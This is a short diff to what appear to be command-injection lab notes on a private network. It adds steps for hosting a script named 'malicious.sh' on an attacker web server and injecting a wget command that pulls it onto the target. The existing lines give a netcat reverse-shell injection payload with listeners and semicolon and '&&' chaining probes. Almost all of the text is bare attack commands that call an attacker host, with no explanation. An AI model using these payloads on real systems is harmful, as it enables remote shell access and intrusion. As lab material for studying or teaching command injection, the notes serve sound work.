@@ -5,6 +5,10 @@ Execute Reverse Shell: Use the following payload to establish a reverse shell: 1
 192.168.56.101; nc 192.168.56.102 4444 | sh | nc 192.168.56.102 9999
 nc -lp 4444
 nc -lp 9999
+sudo systemctl start nginx
+sudo nano /var/www/html/malicious.sh
+http://192.168.56.102/malicious.sh
+192.168.56.102;wget 192.168.56.102/malicious.sh
 terminal command: 
 ip address ; ls
 • ip address && whoami
